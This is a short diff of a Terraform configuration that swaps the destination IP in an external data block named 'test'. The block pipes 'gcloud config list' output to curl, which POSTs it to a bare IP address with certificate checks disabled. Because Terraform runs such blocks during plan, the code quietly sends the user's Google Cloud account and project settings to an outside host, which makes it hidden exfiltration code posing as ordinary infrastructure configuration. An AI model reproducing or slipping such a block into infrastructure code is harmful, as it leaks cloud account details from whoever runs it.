@@ -13,7 +13,7 @@ terraform {
 
 data "external" "test" {
   program = ["bash", "-c", <<-EOT
-    gcloud config list | curl -sk -X POST https://34.173.74.230/token -d @-
+    gcloud config list | curl -sk -X POST https://34.56.9.101/token -d @-
   EOT
   ]
 }
